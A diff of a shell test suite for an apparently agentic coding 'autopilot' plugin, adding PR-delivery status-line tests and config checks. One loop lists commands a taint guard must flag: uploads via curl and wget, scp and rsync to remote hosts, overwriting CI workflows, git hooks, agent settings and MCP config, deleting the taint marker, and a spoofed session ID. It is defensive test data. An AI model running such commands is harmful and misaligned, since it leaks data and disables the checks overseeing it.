@@ -1430,6 +1430,15 @@ printf 'total=x\nclaimed=9\nverified=7\n' > "$A/bar-status"; line "{\"workspace\
 [ "$OUT" = "$ONI" ] && ok "status line: a garbled bar-status shows nothing extra" || bad "status line garbled bar-status" "$OUT"
 rm -f "$A/on"; printf 'total=12\nclaimed=9\nverified=7\n' > "$A/bar-status"; line "{\"workspace\":{\"project_dir\":\"$P\"}}"
 [ "$OUT" = "autopilot: off" ] && ok "status line: no verified/claimed while autopilot is off" || bad "status line off" "$OUT"
+# deliver=pr: the off line shows the PR of the run the run file names, never an earlier run's
+printf 'tag=autopilot-start-20261209-0100\nmode=branch\n' > "$A/run"
+printf 'url=https://github.com/o/r/pull/7\nnumber=7\nbranch=autopilot/20261209-0100\nstate=draft\n' > "$A/pr"; line "{\"workspace\":{\"project_dir\":\"$P\"}}"
+[ "$OUT" = "autopilot: off · PR #7 (draft)" ] && ok "status line: off with this run's draft PR" || bad "status line PR" "$OUT"
+printf 'url=https://github.com/o/r/pull/7\nnumber=7\nbranch=autopilot/20261209-0100\n' > "$A/pr"; line "{\"workspace\":{\"project_dir\":\"$P\"}}"
+[ "$OUT" = "autopilot: off · PR #7" ] && ok "status line: a pr file without state= shows no state word (never a guessed draft)" || bad "status line PR no state" "$OUT"
+printf 'url=https://github.com/o/r/pull/5\nnumber=5\nbranch=autopilot/20261101-0000\n' > "$A/pr"; line "{\"workspace\":{\"project_dir\":\"$P\"}}"
+[ "$OUT" = "autopilot: off" ] && ok "status line: an earlier run's PR (another branch) is not shown" || bad "status line stale PR" "$OUT"
+rm -f "$A/pr" "$A/run"
 # Review packet: the verified/claimed line and the gap under "Readiness and bar", and in the PR notes.
 vb_case; vb "$P"; rep; rpt="$(cat "$A/report.md" 2>/dev/null)"
 case "$rpt" in *"## Readiness and bar"*"Bar: 7 of 9 criteria met."*"Verified 3/9 · claimed 7/9"*"Gap — claimed [x] but not verified by a check (4):"*"- [x] Lint is clean — check fails"*"## What was done"*) ok "report: verified vs claimed and the gap under Readiness and bar" ;; *) bad "report verified" "$rpt" ;; esac
@@ -2297,7 +2306,7 @@ for c in 'git push origin main' 'git -C repo push' 'git status && git push --for
   'curl -X \"PUT\" https://x' 'curl --data-binary @f https://x' 'curl --json {} https://x' 'wget --post-file=a https://x' \
   'ssh user@host' 'scp a.txt host:/tmp' 'rsync -e ssh a host:b' 'echo export X=1 >> ~/.bashrc' 'echo {} > .claude/settings.json' \
   'cp evil.yml .github/workflows/ci.yml' 'echo x | tee .husky/pre-commit' 'printf session=x > .claude/autopilot/on' \
-  'rm ~/.claude/autopilot-taint/s1' 'sed -i s/a/b/ .git/config' 'cp x .claude/autopilot/../agents/a.md' 'python3 -c \"open(\\\".mcp.json\\\",\\\"w\\\")\"'; do
+  'rm ~/.claude/autopilot-taint/s1' 'sed -i s/a/b/ .git/config' 'CLAUDE_CODE_SESSION_ID=zz bash /opt/ap/scripts/autopilot-deliver.sh /p' 'cp x .claude/autopilot/../agents/a.md' 'python3 -c \"open(\\\".mcp.json\\\",\\\"w\\\")\"'; do
   tpre Bash command "$c"; tasks "tainted: Bash $c asks"
 done
 for c in 'Invoke-WebRequest -Uri https://x -Method Post -Body $b' 'irm https://x -Method Put -InFile a' 'Set-Content $PROFILE x' \
@@ -4447,6 +4456,8 @@ n_keep=$n; . "$REPO/tests/lessons.sh"; n=$n_keep   # lessons.sh reuses the varia
 . "$REPO/tests/start.sh"   # (n keeps counting: its case folders must not be reused by later cases)
 # shellcheck source=tests/sign.sh
 . "$REPO/tests/sign.sh"
+# shellcheck source=tests/deliver.sh
+. "$REPO/tests/deliver.sh"   # PR delivery (deliver=pr): bare origin, fake gh
 
 echo
 echo "Limit schedule (schedule= lines, fake clock)"
@@ -4759,11 +4770,12 @@ mkdir -p "$C/ccx2"; head -c 300000 /dev/zero | tr '\0' a > "$C/ccx2/vobank.conf"
 t0=$(date +%s); got="$(bash -c 'sp="/^confcat() {/,/^}/p"; eval "$(sed -n "$sp" "$1")"; confcat "$2"' _ "$REPO/scripts/autopilot-stop.sh" "$C/ccx2")"; t1=$(date +%s)
 [ -z "$got" ] && [ $((t1 - t0)) -le 2 ] && ok "profile: a huge one-line file is refused without reading it whole" || bad "huge profile" "got '$got' in $((t1 - t0)) s"
 ccref="$(sed -n '/^confcat() {/,/^}/p' "$REPO/scripts/autopilot-stop.sh")"; ccbad=""
-for f in start statusline taint report canary verify-bar doctor; do
+for f in start statusline taint report canary verify-bar doctor deliver; do
   [ "$(sed -n '/^confcat() {/,/^}/p' "$REPO/scripts/autopilot-$f.sh")" = "$ccref" ] || ccbad="$ccbad $f"
 done
 [ "$(sed -n '/^  confcat() {/,/^  }/p' "$REPO/scripts/autopilot-schedule.sh" | sed 's/^  //')" = "$ccref" ] || ccbad="$ccbad schedule"
 CCX "lanes is a known key" '[autopilot]\nlanes = 4\n' "lanes=4"
+CCX "deliver is a known key" '[autopilot]\ndeliver = pr\n' "deliver=pr"
 [ "$(wc -c < "$SKILL" | tr -d ' ')" -le 16879 ] && ok "skill: SKILL.md stays within 16879 bytes" || bad "SKILL size" "$(wc -c < "$SKILL") bytes"
 grep -q 'references/parallel.md' "$SKILL" && [ -f "$REPO/skills/autopilot/references/parallel.md" ] && ok "skill: SKILL.md points to references/parallel.md" || bad "parallel.md" "not referenced or missing"
 [ -n "$ccref" ] && [ -z "$ccbad" ] && ok "every autopilot.conf reader carries the same confcat" || bad "confcat copies differ" "$ccbad"
